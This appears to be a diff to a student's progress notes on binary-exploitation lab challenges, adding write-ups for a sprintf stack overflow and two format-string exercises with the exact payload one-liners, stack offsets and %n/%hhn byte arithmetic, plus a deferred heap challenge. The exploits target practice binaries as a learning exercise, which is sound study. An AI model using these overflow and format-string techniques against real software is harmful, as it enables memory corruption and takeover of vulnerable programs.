@@ -87,8 +87,62 @@
   - Address in little-endian: 0x080483f4 → \xf4\x83\x04\x08
 - **Success**: "code flow successfully changed" message displayed
 
-## Current Challenge: ex05
-- **Status**: Not started
+### ex05 ✅
+- **Goal**: Set variable to exact value 0xdeadbeef
+- **Type**: sprintf buffer overflow with function argument
+- **Vulnerability**: `sprintf()` function with no bounds checking
+- **Mechanism**: main() calls vuln(argv[1]), vuln() uses sprintf to copy argument to buffer
+- **Stack Layout**:
+  - Buffer at EBP-0x4c (76 bytes below EBP)
+  - Target variable at EBP-0xc (12 bytes below EBP)
+  - Distance: 0x4c - 0xc = 0x40 = 64 bytes
+- **Target Value**: 0xdeadbeef
+- **Key Learning**: sprintf overflow - similar to strcpy but used for formatting
+- **Exploit**: `./bin $(python -c 'print "A"*64 + "\xef\xbe\xad\xde"')`
+  - 64 bytes to fill buffer
+  - 4 bytes to overwrite variable with 0xdeadbeef
+  - Address in little-endian: 0xdeadbeef → \xef\xbe\xad\xde
+- **Success**: "you have hit the target correctly :)" message displayed
+
+### ex06 ⏸️ (Deferred - Heap Exploitation)
+- **Goal**: Call winner() function through heap exploitation
+- **Type**: Heap buffer overflow with malloc/free manipulation
+- **Status**: In progress with ChatGPT - requires detailed malloc internals knowledge
+- **Notes**: Complex heap exploitation challenge - will complete with ChatGPT's guidance
+
+### ex07 ✅
+- **Goal**: Modify global variable to value 0x40 (64)
+- **Type**: Format string vulnerability
+- **Vulnerability**: `printf(user_input)` without format string - allows arbitrary memory read/write
+- **Mechanism**: Uses `fgets()` to read input, then passes it directly to `printf()`
+- **Target**: Global variable at address 0x80496e4 must equal 0x40
+- **Key Learning**: Format string exploitation - use %n to write byte count to memory address
+- **Exploit**: `python -c 'print "\xe4\x96\x04\x08" + "%60x" + "%4$n"' | ./bin`
+  - Place target address (0x80496e4) at start of input (4 bytes)
+  - Print 60 more bytes using %60x (total printed = 64 = 0x40)
+  - Use %4$n to write the count (64) to the 4th stack argument (our address)
+  - Address in little-endian: 0x80496e4 → \xe4\x96\x04\x08
+- **Success**: "you have modified the target :)" message displayed
+
+### ex08 ✅
+- **Goal**: Modify global variable to value 0x01025544
+- **Type**: Format string vulnerability (advanced - large value)
+- **Vulnerability**: `printf(user_input)` in printbuffer() function
+- **Mechanism**: vuln() reads input with fgets(), passes to printbuffer() which does printf(buffer)
+- **Target**: Global variable at address 0x80496f4 must equal 0x01025544
+- **Key Learning**: Format string with byte-by-byte writes using %hhn for large values
+- **Stack Offset**: Position 12 (verified with test payload)
+- **Exploit**: `python -c 'print "\xf4\x96\x04\x08\xf5\x96\x04\x08\xf6\x96\x04\x08\xf7\x96\x04\x08" + "%52x%12$hhn%17x%13$hhn%173x%14$hhn%255x%15$hhn"' | ./bin`
+  - Four addresses: 0x80496f4, 0x80496f5, 0x80496f6, 0x80496f7 (16 bytes total)
+  - Write byte-by-byte: 0x44, 0x55, 0x02, 0x01
+  - %52x pads to 68 total (0x44), write with %12$hhn
+  - %17x pads to 85 total (0x55), write with %13$hhn
+  - %173x pads to 258 total (0x102, wraps to 0x02), write with %14$hhn
+  - %255x pads to 513 total (0x201, wraps to 0x01), write with %15$hhn
+- **Success**: "you have modified the target :)" message displayed
+
+## Current Challenge: ex09
+- **Status**: Starting analysis
 
 ## Tools to Use
 - GDB with PEDA
